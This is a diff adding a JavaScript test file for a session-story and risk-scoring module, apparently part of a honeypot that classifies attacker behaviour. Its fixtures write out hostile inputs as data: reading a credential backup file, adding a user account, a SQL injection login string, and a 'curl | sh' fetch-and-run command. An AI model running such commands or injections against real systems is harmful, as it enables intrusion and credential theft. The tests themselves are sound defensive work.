@@ -1,0 +1,14 @@
+import { buildStory, riskLabel } from '../../frontend/src/lib/sessionStory.js';
+let failed=0;
+const t=(n,c)=>{ if(!c) failed++; console.log(c?'ok  ':'FAIL',n); };
+const ev=(type,input)=>({type,input});
+let s=buildStory({}); t('empty safe', s.intent==='Not enough activity to tell' && s.risk===0);
+s=buildStory({session:{surface:'TERMINAL',depth:0},events:[ev('SHELL_CMD','whoami'),ev('SHELL_CMD','ls -la')]}); t('recon', s.intent==='Reconnaissance');
+s=buildStory({session:{surface:'TERMINAL',depth:30},milestones:[{kind:'BACKUP_FOUND'},{kind:'CRED_FOUND'}],events:[ev('SHELL_CMD','cat /opt/backups/.env.bak')]}); t('creds+next', s.intent==='Stealing credentials and data' && /database credential/.test(s.line));
+s=buildStory({session:{depth:80},events:[ev('SHELL_CMD','useradd -m x')],canaryHits:2}); t('foothold high', s.intent==='Establishing a foothold' && s.risk>=75 && s.riskLabel==='Critical');
+s=buildStory({session:{depth:10},events:[ev('LOGIN_ATTEMPT',"admin' OR '1'='1")]}); t('inject', s.intent==='Probing for a way in');
+s=buildStory({session:{depth:10,blocked:true},events:[ev('SHELL_CMD','whoami')]}); t('blocked no next', s.next===null && !/Likely next/.test(s.line));
+s=buildStory({session:{depth:999,verdict:'MALICIOUS'},events:[ev('SHELL_CMD','useradd x'),ev('SHELL_CMD','curl a | sh')],canaryHits:9}); t('risk capped', s.risk===100);
+s=buildStory({events:[ev('SHELL_CMD','x'.repeat(100000))]}); t('huge input ok', typeof s.line==='string');
+t('bands', riskLabel(0)==='Low'&&riskLabel(26)==='Medium'&&riskLabel(51)==='High'&&riskLabel(76)==='Critical');
+console.log(`${failed} failed`); process.exit(failed?1:0);
